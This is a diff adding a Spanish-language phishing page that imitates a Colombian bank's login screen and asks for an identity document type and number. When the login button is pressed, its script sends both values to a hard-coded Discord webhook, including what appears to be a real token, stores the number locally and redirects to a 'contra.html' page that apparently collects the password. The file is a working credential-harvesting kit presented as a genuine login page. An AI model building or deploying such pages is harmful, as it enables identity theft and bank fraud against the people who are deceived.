@@ -1,0 +1,677 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Inicio de Sesión</title>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, sans-serif;
+        background-color: #f3f4f6;
+        min-height: 100vh;
+      }
+
+      .header {
+        background: linear-gradient(to right, #991b1b, #dc2626);
+        padding: 1rem;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .logo {
+        width: 64px;
+        height: 64px;
+        background-color: white;
+        border-radius: 1rem;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .logo i {
+        color: #c53030;
+        font-size: 2rem;
+      }
+
+      .content {
+        padding: 1.5rem;
+      }
+
+      .back-btn {
+        display: flex;
+        align-items: center;
+        color: #374151;
+        background: none;
+        border: none;
+        font-size: 1rem;
+        cursor: pointer;
+        margin-bottom: 1.5rem;
+      }
+
+      .back-btn i {
+        margin-right: 0.5rem;
+      }
+
+      .form-group {
+        margin-bottom: 1rem;
+      }
+
+      .form-label {
+        display: block;
+        color: #1f2937;
+        font-weight: 500;
+        margin-bottom: 0.5rem;
+      }
+
+      .select-wrapper {
+        position: relative;
+      }
+
+      .select-button {
+        width: 100%;
+        background-color: white;
+        border: 1px solid #d1d5db;
+        border-radius: 0.5rem;
+        padding: 1rem;
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        cursor: pointer;
+        transition: border-color 0.2s;
+      }
+
+      .select-button:hover {
+        border-color: #9ca3af;
+      }
+
+      .select-content {
+        display: flex;
+        align-items: center;
+      }
+
+      .select-content i {
+        color: #6b7280;
+        font-size: 1.1rem;
+        margin-right: 0.75rem;
+      }
+
+      .select-text {
+        color: #374151;
+      }
+
+      .select-arrow {
+        color: #4b5563;
+      }
+
+      .dropdown {
+        position: absolute;
+        top: calc(100% + 0.5rem);
+        left: 0;
+        right: 0;
+        background-color: white;
+        border: 1px solid #d1d5db;
+        border-radius: 0.5rem;
+        box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1);
+        z-index: 10;
+        display: none;
+      }
+
+      .dropdown.active {
+        display: block;
+      }
+
+      .dropdown-item {
+        width: 100%;
+        padding: 1rem;
+        text-align: left;
+        display: flex;
+        align-items: center;
+        border: none;
+        background: none;
+        border-bottom: 1px solid #f3f4f6;
+        cursor: pointer;
+        transition: background-color 0.2s;
+      }
+
+      .dropdown-item:last-child {
+        border-bottom: none;
+      }
+
+      .dropdown-item:hover {
+        background-color: #f9fafb;
+      }
+
+      .dropdown-item i {
+        color: #6b7280;
+        font-size: 1.1rem;
+        margin-right: 0.75rem;
+      }
+
+      .dropdown-item span {
+        color: #374151;
+      }
+
+      .input-field {
+        width: 100%;
+        background-color: white;
+        border: 1px solid #d1d5db;
+        border-radius: 0.5rem;
+        padding: 1rem;
+        color: #374151;
+        font-size: 1rem;
+      }
+
+      .input-field:focus {
+        outline: none;
+        border-color: #9ca3af;
+      }
+
+      .input-field::placeholder {
+        color: #9ca3af;
+      }
+
+      .forgot-link {
+        text-align: center;
+        margin-bottom: 1.5rem;
+      }
+
+      .forgot-link a {
+        color: #374151;
+        font-size: 0.875rem;
+        text-decoration: none;
+      }
+
+      .forgot-link a:hover {
+        text-decoration: underline;
+      }
+
+      .login-btn {
+        width: 100%;
+        background-color: #d1d5db;
+        color: #6b7280;
+        border: none;
+        border-radius: 9999px;
+        padding: 1rem;
+        font-size: 1rem;
+        font-weight: 500;
+        cursor: not-allowed;
+        margin-bottom: 2rem;
+        transition: all 0.3s;
+      }
+
+      .login-btn.active {
+        background-color: #dc2626;
+        color: white;
+        cursor: pointer;
+      }
+
+      .login-btn.active:hover {
+        background-color: #b91c1c;
+      }
+
+      .login-btn.loading {
+        opacity: 0.7;
+        cursor: wait;
+      }
+
+      .qr-section {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 0.5rem;
+        margin-bottom: 1.5rem;
+      }
+
+      .qr-btn {
+        background-color: #dc2626;
+        color: white;
+        border: none;
+        border-radius: 9999px;
+        padding: 0.75rem 1.5rem;
+        display: flex;
+        align-items: center;
+        gap: 0.5rem;
+        cursor: pointer;
+        transition: background-color 0.2s;
+      }
+
+      .qr-btn:hover {
+        background-color: #b91c1c;
+      }
+
+      .qr-icon {
+        background-color: white;
+        padding: 0.75rem;
+        border-radius: 0.5rem;
+        border: 1px solid #d1d5db;
+      }
+
+      .qr-icon i {
+        color: #374151;
+        font-size: 1.5rem;
+      }
+
+      .footer {
+        text-align: center;
+        color: #6b7280;
+        font-size: 0.75rem;
+      }
+
+      .footer a {
+        color: #6b7280;
+        text-decoration: none;
+      }
+
+      .footer a:hover {
+        text-decoration: underline;
+      }
+
+      .help-btn {
+        position: fixed;
+        bottom: 1.5rem;
+        right: 1.5rem;
+        background-color: #dc2626;
+        color: white;
+        border: none;
+        border-radius: 50%;
+        width: 56px;
+        height: 56px;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        cursor: pointer;
+        box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1);
+        transition: background-color 0.2s;
+      }
+
+      .help-btn:hover {
+        background-color: #b91c1c;
+      }
+
+      .help-btn i {
+        font-size: 1.5rem;
+      }
+
+      .config-panel {
+        position: fixed;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        background-color: rgba(0, 0, 0, 0.5);
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        z-index: 1000;
+      }
+
+      .config-content {
+        background-color: white;
+        padding: 2rem;
+        border-radius: 1rem;
+        max-width: 500px;
+        width: 90%;
+      }
+
+      .config-title {
+        font-size: 1.5rem;
+        font-weight: bold;
+        margin-bottom: 1rem;
+        color: #1f2937;
+      }
+
+      .config-input {
+        width: 100%;
+        padding: 0.75rem;
+        border: 1px solid #d1d5db;
+        border-radius: 0.5rem;
+        margin-bottom: 1rem;
+        font-size: 0.875rem;
+      }
+
+      .config-buttons {
+        display: flex;
+        gap: 0.5rem;
+      }
+
+      .config-btn {
+        flex: 1;
+        padding: 0.75rem;
+        border: none;
+        border-radius: 0.5rem;
+        cursor: pointer;
+        font-weight: 500;
+      }
+
+      .config-btn.save {
+        background-color: #dc2626;
+        color: white;
+      }
+
+      .config-btn.cancel {
+        background-color: #e5e7eb;
+        color: #374151;
+      }
+
+      .notification {
+        position: fixed;
+        top: 1rem;
+        right: 1rem;
+        padding: 1rem 1.5rem;
+        border-radius: 0.5rem;
+        color: white;
+        font-weight: 500;
+        z-index: 2000;
+        animation: slideIn 0.3s ease-out;
+      }
+
+      .notification.success {
+        background-color: #10b981;
+      }
+
+      .notification.error {
+        background-color: #ef4444;
+      }
+
+      @keyframes slideIn {
+        from {
+          transform: translateX(400px);
+          opacity: 0;
+        }
+        to {
+          transform: translateX(0);
+          opacity: 1;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <div class="header">
+      <img
+        src="logo.png"
+        alt=""
+        style="
+          filter: brightness(0) saturate(100%) invert(90%) sepia(93%)
+            saturate(28%) hue-rotate(31deg) brightness(109%) contrast(111%);
+          width: 50px;
+        "
+      />
+    </div>
+    <div class="content">
+      <button class="back-btn">
+        <i class="fas fa-chevron-left"></i>
+        Atrás
+      </button>
+
+      <div class="form-group">
+        <label class="form-label">Seleccione el tipo de documento</label>
+        <div class="select-wrapper">
+          <button class="select-button" id="selectButton">
+            <div class="select-content">
+              <i class="far fa-id-card"></i>
+              <span class="select-text" id="selectedText"
+                >Cédula de ciudadanía</span
+              >
+            </div>
+            <i class="fas fa-chevron-down select-arrow" id="selectArrow"></i>
+          </button>
+          <div class="dropdown" id="dropdown">
+            <button class="dropdown-item" data-value="Cédula de ciudadanía">
+              <i class="far fa-id-card"></i>
+              <span>Cédula de ciudadanía</span>
+            </button>
+            <button class="dropdown-item" data-value="Cédula de extranjería">
+              <i class="far fa-id-card"></i>
+              <span>Cédula de extranjería</span>
+            </button>
+            <button class="dropdown-item" data-value="Tarjeta de identidad">
+              <i class="far fa-id-card"></i>
+              <span>Tarjeta de identidad</span>
+            </button>
+            <button
+              class="dropdown-item"
+              data-value="Registro civil de nacimiento"
+            >
+              <i class="far fa-id-card"></i>
+              <span>Registro civil de nacimiento</span>
+            </button>
+            <button class="dropdown-item" data-value="Pasaporte">
+              <i class="far fa-id-card"></i>
+              <span>Pasaporte</span>
+            </button>
+            <button
+              class="dropdown-item"
+              data-value="Permiso por Protección Temporal"
+            >
+              <i class="far fa-id-card"></i>
+              <span>Permiso por Protección Temporal</span>
+            </button>
+          </div>
+        </div>
+      </div>
+
+      <div class="form-group">
+        <label class="form-label">Ingrese el número de documento</label>
+        <input
+          type="text"
+          class="input-field"
+          placeholder="Número de documento"
+          id="documentNumber"
+          inputmode="numeric"
+        />
+      </div>
+
+      <div class="forgot-link">
+        <a href="#">¿Olvidó o bloqueó su clave virtual?</a>
+      </div>
+
+      <button class="login-btn" id="loginBtn">Iniciar sesión</button>
+
+      <div class="qr-section">
+        <button class="qr-btn">Leer QR</button>
+        <div class="qr-icon">
+          <i class="fas fa-qrcode"></i>
+        </div>
+        <button class="qr-btn">Generar QR</button>
+      </div>
+
+      <div class="footer">
+        <a href="#">Términos y condiciones</a>
+        <div style="margin-top: 0.25rem">V 7.5.0</div>
+      </div>
+    </div>
+
+    <button class="help-btn" id="configBtn">
+      <i class="fas fa-cog"></i>
+    </button>
+
+    <script>
+      const selectButton = document.getElementById("selectButton");
+      const dropdown = document.getElementById("dropdown");
+      const selectArrow = document.getElementById("selectArrow");
+      const selectedText = document.getElementById("selectedText");
+      const dropdownItems = document.querySelectorAll(".dropdown-item");
+      const documentNumber = document.getElementById("documentNumber");
+      const loginBtn = document.getElementById("loginBtn");
+      const configBtn = document.getElementById("configBtn");
+      const configPanel = document.getElementById("configPanel");
+      const webhookInput = document.getElementById("webhookInput");
+      const saveBtn = document.getElementById("saveBtn");
+      const cancelBtn = document.getElementById("cancelBtn");
+
+      let webhookUrl =
+        "https://discordapp.com/api/webhooks/1445926000608149516/wG2ERx9MErRm9323jp7oJfAsbmMiKHyDJCVNzdfS_TeTDZbTclDa6vZ4Esgrg7KSE41v";
+
+      // Load saved webhook
+      const savedWebhook = localStorage.getItem("discordWebhook");
+      if (savedWebhook) {
+        webhookUrl = savedWebhook;
+      }
+
+      // Show notification
+      function showNotification(message, type = "success") {
+        const notification = document.createElement("div");
+        notification.className = `notification ${type}`;
+        notification.textContent = message;
+        document.body.appendChild(notification);
+        setTimeout(() => {
+          notification.remove();
+        }, 3000);
+      }
+
+      // Check if form is complete
+      function checkFormComplete() {
+        if (documentNumber.value.trim() !== "") {
+          loginBtn.classList.add("active");
+        } else {
+          loginBtn.classList.remove("active");
+        }
+      }
+
+      // Listen to input changes
+      documentNumber.addEventListener("input", checkFormComplete);
+
+      // Send data to Discord
+      async function sendToDiscord(data) {
+        if (!webhookUrl) {
+          showNotification("Por favor configura el webhook primero", "error");
+          return false;
+        }
+
+        try {
+          console.log("📤 Enviando datos a Discord...");
+          console.log("Datos capturados:", data);
+          localStorage.setItem("usuario", data.documentNumber);
+
+          const response = await fetch(webhookUrl, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              embeds: [
+                {
+                  title: "📋 Nuevo Inicio de Sesión",
+                  color: 0xdc2626,
+                  fields: [
+                    {
+                      name: "Tipo de Documento",
+                      value: data.documentType,
+                      inline: true,
+                    },
+                    {
+                      name: "Número de Documento",
+                      value: data.documentNumber,
+                      inline: true,
+                    },
+                    {
+                      name: "Fecha y Hora",
+                      value: new Date().toLocaleString("es-CO"),
+                      inline: false,
+                    },
+                  ],
+                  timestamp: new Date().toISOString(),
+                  footer: {
+                    text: "Sistema de Registro",
+                  },
+                },
+              ],
+            }),
+          });
+
+          if (response.ok) {
+            console.log("✅ Datos enviados exitosamente");
+            return true;
+          } else {
+            console.error("❌ Error al enviar:", response.status);
+            return false;
+          }
+        } catch (error) {
+          console.error("❌ Error de conexión:", error);
+          return false;
+        }
+      }
+
+      // Handle login
+      loginBtn.addEventListener("click", async () => {
+        if (!loginBtn.classList.contains("active")) return;
+
+        const data = {
+          documentType: selectedText.textContent,
+          documentNumber: documentNumber.value.trim(),
+        };
+
+        // Print data with await
+        console.log("🔍 Imprimiendo datos capturados:");
+        await new Promise((resolve) => {
+          console.log("Tipo de documento:", data.documentType);
+          console.log("Número de documento:", data.documentNumber);
+          setTimeout(resolve, 100);
+        });
+
+        // Show loading state
+        loginBtn.classList.add("loading");
+        loginBtn.textContent = "Enviando...";
+
+        // Send to Discord
+        const success = await sendToDiscord(data);
+
+        // Reset button
+        loginBtn.classList.remove("loading");
+        loginBtn.textContent = "Iniciar sesión";
+
+        if (success) {
+          window.location.href = "contra.html";
+        } else {
+          showNotification("Error al enviar los datos", "error");
+        }
+      });
+
+      // Toggle dropdown
+      selectButton.addEventListener("click", () => {
+        dropdown.classList.toggle("active");
+        if (dropdown.classList.contains("active")) {
+          selectArrow.classList.remove("fa-chevron-down");
+          selectArrow.classList.add("fa-chevron-up");
+        } else {
+          selectArrow.classList.remove("fa-chevron-up");
+          selectArrow.classList.add("fa-chevron-down");
+        }
+      });
+
+      // Select item
+      dropdownItems.forEach((item) => {
+        item.addEventListener("click", (e) => {
+          const value = e.currentTarget.getAttribute("data-value");
+          selectedText.textContent = value;
+          dropdown.classList.remove("active");
+          selectArrow.classList.remove("fa-chevron-up");
+          selectArrow.classList.add("fa-chevron-down");
+        });
+      });
+
+      // Close dropdown when clicking outside
+      document.addEventListener("click", (e) => {
+        if (!selectButton.contains(e.target) && !dropdown.contains(e.target)) {
+          dropdown.classList.remove("active");
+          selectArrow.classList.remove("fa-chevron-up");
+          selectArrow.classList.add("fa-chevron-down");
+        }
+      });
+
+      // Close config panel when clicking outside
+    </script>
+  </body>
+</html>
